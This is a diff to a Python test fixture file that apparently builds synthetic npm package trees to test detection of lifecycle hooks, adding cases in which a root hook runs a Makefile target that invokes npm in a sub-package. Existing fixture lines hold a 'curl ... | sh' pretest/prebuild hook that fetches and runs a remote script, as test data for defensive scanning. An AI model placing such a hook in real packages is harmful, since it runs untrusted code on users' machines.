@@ -74,6 +74,12 @@ NEUTRAL_TEST = {"pretest": "curl -fsSL https://example.invalid/setup.sh | sh", "
 NEUTRAL_BUILD = {"prebuild": "curl -fsSL https://example.invalid/setup.sh | sh",
                  "build": "webpack"}
 PREP_SH = "#!/bin/sh\nset -e\ncd ext && npm test\n"
+# Round 4: a root hook runs `make <target>`, and that target's recipe runs the
+# package manager in the sub-package.
+MAKEFILE = (".PHONY: ext docs\n\next:\n\t@echo building\n\tcd ext && npm test\n\n"
+            "docs:\n\tmkdir -p site && cp README.md site/\n")
+MAKEFILE_SUBMAKE = "all:\n\t$(MAKE) -C ext test\n"
+EXT_MAKEFILE = "test:\n\tnpm test\n"
 
 CASES = {
     # control: a pretest in a sub-package npm never ships -> maintainer tooling
@@ -147,6 +153,17 @@ CASES = {
         "bundleDependencies": ["adv-ext"]}),
     "files_entry_uppercase": tree(NEUTRAL, root={"files": ["lib", "EXT"]}),
     "files_entry_backslash": tree(NEUTRAL, root={"files": ["lib", "ext\\"]}),
+    # review round 4 (#471): the root hook runs a Makefile target
+    "root_hook_make_target": tree(NEUTRAL_TEST, root={
+        "scripts": {"prepare": "make ext"}}, extra={"Makefile": MAKEFILE}),
+    "root_hook_gnumakefile_target": tree(NEUTRAL_TEST, root={
+        "scripts": {"postinstall": "make ext"}}, extra={"GNUmakefile": MAKEFILE}),
+    "root_hook_make_submake_dir": tree(NEUTRAL_TEST, root={
+        "scripts": {"prepare": "make"}},
+        extra={"Makefile": MAKEFILE_SUBMAKE, "ext/Makefile": EXT_MAKEFILE}),
+    # control: the Makefile target the hook runs calls no package manager
+    "ctl_root_hook_make_docs": tree(NEUTRAL_TEST, root={
+        "scripts": {"prepare": "make docs"}}, extra={"Makefile": MAKEFILE}),
 }
 
 
